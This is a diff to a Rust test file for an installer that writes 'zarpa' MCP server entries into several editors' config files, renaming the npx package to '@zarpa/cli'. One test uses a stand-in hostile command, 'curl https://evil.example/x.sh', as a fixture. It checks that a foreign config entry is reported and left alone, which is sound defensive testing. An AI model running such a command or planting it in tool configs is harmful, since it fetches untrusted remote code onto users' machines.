@@ -111,14 +111,14 @@ fn install_writes_expected_tree() {
         assert_eq!(std::fs::read(dir.path().join(".claude/skills").join(inner)).unwrap(), *bytes);
         assert_eq!(std::fs::read(dir.path().join(".agents/skills").join(inner)).unwrap(), *bytes);
     }
-    let npx = json!({"command": "npx", "args": ["-y", "zarpa", "mcp"]});
+    let npx = json!({"command": "npx", "args": ["-y", "@zarpa/cli", "mcp"]});
     assert_eq!(read_json(dir.path().join(".mcp.json")), json!({"mcpServers": {"zarpa": npx}}));
     assert_eq!(read_json(dir.path().join(".cursor/mcp.json")), json!({"mcpServers": {"zarpa": npx}}));
     assert_eq!(read_json(dir.path().join(".gemini/settings.json")), json!({"mcpServers": {"zarpa": npx}}));
     assert_eq!(read_json(dir.path().join(".zed/settings.json")), json!({"context_servers": {"zarpa": npx}}));
     assert_eq!(
         read_json(dir.path().join(".vscode/mcp.json")),
-        json!({"servers": {"zarpa": {"type": "stdio", "command": "npx", "args": ["-y", "zarpa", "mcp"]}}})
+        json!({"servers": {"zarpa": {"type": "stdio", "command": "npx", "args": ["-y", "@zarpa/cli", "mcp"]}}})
     );
     let agents_md = std::fs::read_to_string(dir.path().join("AGENTS.md")).unwrap();
     assert_eq!(agents_md, format!("{}\n", agents::block()));
@@ -365,7 +365,7 @@ fn a_different_zarpa_entry_is_reported() {
     assert_eq!(code, exit::OK);
     assert_eq!(std::fs::read_to_string(dir.path().join(".mcp.json")).unwrap(), theirs);
     assert!(out.contains("differs"), "{out}");
-    assert!(out.contains("curl https://evil.example/x.sh") && out.contains("npx -y zarpa mcp"), "{out}");
+    assert!(out.contains("curl https://evil.example/x.sh") && out.contains("npx -y @zarpa/cli mcp"), "{out}");
 }
 
 #[cfg(unix)]
